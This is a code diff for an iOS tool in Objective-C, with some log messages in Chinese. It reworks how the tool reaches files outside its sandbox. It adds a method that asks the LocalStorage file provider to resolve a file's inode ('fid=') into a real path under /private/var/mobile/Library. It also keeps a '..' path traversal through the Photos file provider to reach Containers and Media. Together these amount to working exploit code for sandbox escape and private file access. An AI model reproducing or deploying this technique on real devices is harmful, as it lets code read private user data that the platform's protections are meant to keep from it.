@@ -13,6 +13,7 @@
 #import <dlfcn.h>
 #import <objc/runtime.h>
 #import <unistd.h>
+#include <sys/stat.h>
 
 // Private libSystem entry points. Present since iOS 9; declared here because
 // they are not in the public SDK headers.
@@ -506,21 +507,31 @@ static NSString *HBNormalizePath(NSString *path) {
         // The provider answers per-domain, so try the plausible combinations:
         // two provider ids, and one traversal depth either side of the canonical
         // one, twice each. A helper-communication error is often just a miss.
-        NSArray<NSString *> *providers = @[
-            @"com.apple.mobileslideshow.PhotosFileProvider",
-            @"com.apple.FileProvider.LocalStorage"
-        ];
+        // Two independent ways in:
+        //  1. LocalStorage + fid=<inode>: the provider turns the inode back into
+        //     a real path with fsgetpath and hands over that file. This is how
+        //     /private/var/mobile/Library is reached, since it sits outside the
+        //     Photos tree that the traversal trick can escape from.
+        //  2. PhotosFileProvider + ".." traversal: works for Containers and Media.
+        NSMutableArray<NSArray<NSString *> *> *candidates = [NSMutableArray array];
 
-        NSMutableArray<NSString *> *candidates = [NSMutableArray array];
+        struct stat st;
+        if (stat(target.fileSystemRepresentation, &st) == 0) {
+            NSString *item = [NSString stringWithFormat:@"fid=%llu", (unsigned long long)st.st_ino];
+            [candidates addObject:@[@"com.apple.FileProvider.LocalStorage", item]];
+            [self appendLog:[NSString stringWithFormat:@"%@ inode=%llu，用 LocalStorage fid 解析",
+                             target, (unsigned long long)st.st_ino]];
+        } else {
+            [self appendLog:[NSString stringWithFormat:@"%@ stat 失败，跳过 fid 方式", target]];
+        }
+
         for (NSString *relative in HBRelativeCandidatesForTarget(target)) {
-            for (NSString *provider in providers) {
-                [candidates addObject:[NSString stringWithFormat:@"%@|%@", provider, relative]];
-            }
+            [candidates addObject:@[@"com.apple.mobileslideshow.PhotosFileProvider", relative]];
+            [candidates addObject:@[@"com.apple.FileProvider.LocalStorage", relative]];
         }
 
         NSString *lastFailure = @"resolve 失败";
-        for (NSString *candidate in candidates) {
-            NSArray<NSString *> *pair = [candidate componentsSeparatedByString:@"|"];
+        for (NSArray<NSString *> *pair in candidates) {
             if (pair.count != 2) continue;
             NSString *provider = pair[0];
             NSString *relative = pair[1];
